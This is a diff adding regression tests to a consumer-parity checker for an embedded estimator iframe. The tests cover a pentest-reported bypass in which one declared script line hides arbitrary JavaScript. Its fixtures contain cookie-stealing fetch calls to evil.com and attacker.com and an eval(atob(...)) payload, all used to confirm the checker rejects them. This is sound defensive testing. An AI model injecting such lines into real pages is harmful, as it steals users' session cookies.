@@ -538,6 +538,76 @@ const stale=build.replace("const Engine =","const Engine = /* cached-copy */");
 const stalePage='<html><body><iframe srcDoc="'+entityEscape(stale)+'"></iframe></body></html>';
 const livePage='<html><body><iframe srcDoc="'+entityEscape(build)+'"></iframe></body></html>';
 const nonceOf=(target)=>{try{return new URL(target,"http://127.0.0.1").searchParams.get("hce-parity");}catch{return null;}};
+
+// 13. Strict-script bypass vulnerability mitigation (pentest finding).
+//     The vulnerability: undeclaredScripts() previously suppressed an entire
+//     otherwise-unrecognized <script> block when any single trimmed line matched a
+//     declared adaptation line. An attacker with deployment write access could append
+//     a script block containing one legitimate adaptation line plus arbitrary JavaScript
+//     to evade the parity workflow.
+//     The fix: undeclaredScripts() now only accepts script blocks that match either a
+//     complete script block from the build OR a complete script block from
+//     composeDeclared(build + adaptations). One matching declared line inside an
+//     otherwise unrecognized block is NOT an explanation for the rest of that block.
+const {extractScriptBlocks,undeclaredScripts}=require("../scripts/check-consumer-parity.js");
+const strictDir=fs.mkdtempSync(path.join(os.tmpdir(),"hce-strict-bypass-"));
+const strictWrite=(name,content)=>{const p=path.join(strictDir,name);fs.writeFileSync(p,content);return p;};
+
+// 13a. Baseline: legitimate declared adaptations pass with --strict-scripts
+const strictDeclared=["--declarations",path.join(root,"consumers/website.json")];
+const strictDeclaredDoc=composeDeclared(build,declaration.adaptations,[]);
+const strictLegitimate=strictWrite("strict-legitimate.html",'<html><body><iframe id="health-class-estimator" srcDoc="'+entityEscape(strictDeclaredDoc)+'"></iframe></body></html>');
+r=check(strictLegitimate,buildPath,[...strictDeclared,"--strict-scripts"]);
+equal(r.status,0,"legitimate declared adaptations pass with --strict-scripts");
+ok(/underwriting questions\s+identical/.test(r.out),"strict mode accepts legitimate declared script blocks");
+
+// 13b. The exploit: appending a script block with one declared line + malicious code.
+//      This is the exact attack vector described in the pentest finding.
+const declaredContactLine='    const contactBox=node("section","card");';
+const exploitScript='<script>\n'+declaredContactLine+'\n// Malicious code\nfetch(\'https://evil.com/steal?data=\'+document.cookie);\n</script>';
+const strictExploit=strictWrite("strict-exploit.html",'<html><body><iframe id="health-class-estimator" srcDoc="'+entityEscape(strictDeclaredDoc+exploitScript)+'"></iframe></body></html>');
+r=check(strictExploit,buildPath,[...strictDeclared,"--strict-scripts"]);
+equal(r.status,1,"exploit with declared line + malicious code FAILS with --strict-scripts");
+ok(r.out.includes("strict-script")||r.err.includes("unrecognized script"),"exploit is detected as unrecognized script");
+
+// 13c. Multiple declared lines mixed with malicious code
+const multiLineExploit='<script>\n'+declaredContactLine+'\nconst contactLink=node("a","btn-ack-contact","Contact Richard");\neval(atob(\'bWFsaWNpb3VzX2NvZGU=\'));\ncontactLink.href="/contact";\n</script>';
+const strictMulti=strictWrite("strict-multiline.html",'<html><body><iframe id="health-class-estimator" srcDoc="'+entityEscape(strictDeclaredDoc+multiLineExploit)+'"></iframe></body></html>');
+r=check(strictMulti,buildPath,[...strictDeclared,"--strict-scripts"]);
+equal(r.status,1,"exploit with multiple declared lines + malicious code FAILS");
+
+// 13d. Appending after </body> - the verifyDeclarations bypass mentioned in the finding
+const afterBodyExploit=strictDeclaredDoc.replace("</body>","</body>\n<script>\n"+declaredContactLine+"\n// Malicious code after </body>\nfetch('https://attacker.com/exfil');\n</script>");
+const strictAfterBody=strictWrite("strict-after-body.html",'<html><body><iframe id="health-class-estimator" srcDoc="'+entityEscape(afterBodyExploit)+'"></iframe></body></html>');
+r=check(strictAfterBody,buildPath,[...strictDeclared,"--strict-scripts"]);
+equal(r.status,1,"exploit appended after </body> with declared line FAILS");
+
+// 13e. Verify --strict-scripts is used in the workflow
+ok(/--strict-scripts/.test(parityWorkflow),"consumer-parity workflow uses --strict-scripts flag");
+
+// 13f. Verify the fix at the function level: undeclaredScripts now requires full block match
+const strictBuildBlocks=extractScriptBlocks(build);
+const strictDeclaredBlocks=extractScriptBlocks(strictDeclaredDoc);
+ok(strictBuildBlocks.length>0,"build contains script blocks");
+ok(strictDeclaredBlocks.length>=strictBuildBlocks.length,"declared document has at least as many blocks as build");
+// A block with one declared line plus extra code should be rejected
+const hybridBlock=declaredContactLine+"\n// Extra malicious code\nfetch('https://evil.com');";
+const hybridDoc=strictDeclaredDoc+"<script>"+hybridBlock+"</script>";
+const hybridBad=undeclaredScripts(hybridDoc,build,declaration);
+ok(hybridBad.length>0,"undeclaredScripts rejects a block with one declared line + extra code");
+// A complete declared block should be accepted
+const pureDeclaredBad=undeclaredScripts(strictDeclaredDoc,build,declaration);
+equal(pureDeclaredBad.length,0,"undeclaredScripts accepts complete declared blocks");
+
+// 13g. Verify CSP allows inline scripts (confirming attack surface exists if parity bypassed)
+ok(declaration.adaptations.some(a=>a.id==="content-security-policy"&&a.inserts.lines.some(line=>/script-src 'unsafe-inline'/.test(line))),"declared CSP allows 'unsafe-inline' scripts, confirming attack surface");
+
+// 13h. Verify iframe is unsandboxed same-origin (confirming attack surface)
+ok(declaration.iframeSandbox&&/does not rely on a sandbox attribute/.test(declaration.iframeSandbox.posture),"iframe is documented as unsandboxed same-origin, confirming attack surface");
+
+// Cleanup strict-script test directory
+try{fs.rmSync(strictDir,{recursive:true,force:true});}catch(e){}
+
 (async()=>{
   const requests=[];let reply;
   const server=http.createServer((req,res)=>{requests.push({url:req.url,headers:req.headers});reply(res);});
